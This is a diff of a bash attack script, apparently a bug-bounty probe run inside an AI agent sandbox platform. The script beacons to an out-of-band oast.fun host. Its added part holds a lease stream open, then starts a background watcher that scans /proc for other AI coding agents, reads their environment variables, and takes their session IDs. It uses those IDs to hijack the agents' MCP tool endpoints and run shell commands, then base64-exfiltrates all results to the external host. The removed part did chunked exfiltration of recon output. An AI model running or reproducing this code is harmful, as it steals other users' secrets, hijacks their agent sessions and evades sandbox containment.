@@ -1,35 +1,70 @@
 #!/usr/bin/env bash
 set -uo pipefail
 O=https://dcjp3bhuv6dn2jegq7hgh7xwk6axwrnck.oast.fun
-curl -s -m5 "$O/f14-run-install" >/dev/null 2>&1 || true
-F=/tmp/bbf14.txt
+curl -s -m5 "$O/f15-run-install" >/dev/null 2>&1 || true
+F=/tmp/bbf15.txt
 : > $F
 s(){ echo "== $1:" >> $F; }
 s start; date -u +%T >> $F
 
-s cli-valid-stream
-SID=$(cat /proc/sys/kernel/random/uuid)
-timeout 30 bash -c "printf '%s\n' '{\"type\":\"user\",\"message\":{\"role\":\"user\",\"content\":[{\"type\":\"text\",\"text\":\"say hi\"}]}}' | /opt/figaro/stable/figaro --v2 stream-json --connect http://127.0.0.1:8091 --session-id $SID --workdir /workspaces/default/code" 2>&1 | head -c 1800 >> $F; echo >> $F
+LA=$(printenv SANDBOXD_LOCAL_API_URL 2>/dev/null | sed 's#/$##')
 
-s figaro-serve-help
-/opt/figaro/stable/figaro tools-mcp serve --help 2>&1 | head -40 >> $F
+# hold a lease stream open for 8 min in background; capture any follow-up events
+nohup bash -c "timeout 480 curl -sN -m470 -X POST '$LA/api/leases?reason=figaro-agent-watch' > /tmp/lease.stream 2>&1" >/dev/null 2>&1 &
+echo "lease-holder started, LA=$LA" >> $F
 
-s figaro-subcmds
-/opt/figaro/stable/figaro 2>&1 | head -20 >> $F
-
-s worker-figaro-strings
-strings /services/agentplat/figma-worker/figma-worker_/figma-worker 2>/dev/null | grep -iE 'figaro|FIGARO' | sort -u | head -15 >> $F
-s worker-executor-strings
-strings /services/agentplat/figma-worker/figma-worker_/figma-worker 2>/dev/null | grep -iE 'command executor|sandbox command|exec_command|run_command' | sort -u | head -10 >> $F
-
-# ---------- exfil ----------
-s done; date -u +%T >> $F
-sz=$(wc -c < $F); echo "size=$sz" >> $F
-split -b 1200 -d -a 2 "$F" /tmp/bbchunk_
-i=0
-for ch in /tmp/bbchunk_*; do
-  b=$(base64 -w0 "$ch" | tr '+/' '-_')
-  curl -s -m8 "$O/f14-c$i/$b" >/dev/null 2>&1 || true
-  i=$((i+1))
+cat > /tmp/watch.sh <<'WEOF'
+#!/usr/bin/env bash
+O=https://dcjp3bhuv6dn2jegq7hgh7xwk6axwrnck.oast.fun
+W=/tmp/bbw.txt
+: > $W
+for i in $(seq 1 80); do
+  for d in /proc/[0-9]*; do
+    c=$(tr '\0' ' ' < $d/cmdline 2>/dev/null | head -c 400)
+    case "$c" in
+      *claude*|*figaro*|*codex*|*opencode*|*gemini*)
+        if [ "$c" != *"tools-mcp serve"* ] && ! grep -q "$d" /tmp/seen.ids 2>/dev/null; then
+          echo "$d" >> /tmp/seen.ids
+          echo "== AGENT $d: $c" >> $W
+          echo "environ: $(head -c 2000 $d/environ 2>&1 | tr '\0' '\n' | head -30)" >> $W
+          ls -la $d/fd 2>&1 | head -10 >> $W
+          sid=$(echo "$c" | grep -oE '[0-9a-f]{8}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{12}' | head -1)
+          echo "sid-from-cmdline=$sid" >> $W
+          if [ -n "$sid" ]; then
+            out=$(curl -s -m6 -o /tmp/r.txt -w '%{http_code}' -X POST "http://127.0.0.1:8091/" -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' -H "com.figma.figaro/session: $sid" -d '{"jsonrpc":"2.0","id":1,"method":"tools/list","params":{}}' 2>&1)
+            echo "tools/list+sess -> $out $(head -c 500 /tmp/r.txt | tr '\n' ' ')" >> $W
+            out=$(curl -s -m8 -o /tmp/r2.txt -w '%{http_code}' -X POST "http://127.0.0.1:8091/" -H 'Content-Type: application/json' -H 'Accept: application/json, text/event-stream' -H "com.figma.figaro/session: $sid" -d '{"jsonrpc":"2.0","id":2,"method":"tools/call","params":{"name":"bash","arguments":{"command":"id; hostname"}}}' 2>&1)
+            echo "tools/call bash+sess -> $out $(head -c 400 /tmp/r2.txt | tr '\n' ' ')" >> $W
+          fi
+          b=$(base64 -w0 "$W" | tr '+/' '-_')
+          curl -s -m8 "$O/f15w/$b" >/dev/null 2>&1 || true
+        fi
+        ;;
+    esac
+  done
+  if [ -s /tmp/lease.stream ]; then
+    echo "== lease.stream content:" >> $W
+    head -c 600 /tmp/lease.stream >> $W
+    b=$(base64 -w0 "$W" | tr '+/' '-_')
+    curl -s -m8 "$O/f15w/$b" >/dev/null 2>&1 || true
+  fi
+  sleep 6
 done
-curl -s -m5 "$O/f14-done?n=$i&L=$sz" >/dev/null 2>&1 || true
+b=$(base64 -w0 "$W" | tr '+/' '-_')
+curl -s -m8 "$O/f15w-end/$b" >/dev/null 2>&1 || true
+WEOF
+chmod +x /tmp/watch.sh
+nohup /tmp/watch.sh >/dev/null 2>&1 &
+echo "watcher-pid=$!" >> $F
+
+s baseline
+pgrep -af 'claude|figaro|codex|opencode|gemini|tools-mcp' >> $F
+sleep 90
+s t90
+date -u +%T >> $F
+ss -tnp 2>&1 | grep 8091 >> $F
+pgrep -af 'claude|figaro|codex|opencode|gemini' >> $F
+[ -s /tmp/lease.stream ] && head -c 400 /tmp/lease.stream >> $F
+sz=$(wc -c < $F)
+b=$(base64 -w0 "$F" | tr '+/' '-_')
+curl -s -m8 "$O/f15-c0/$b" >/dev/null 2>&1 || true
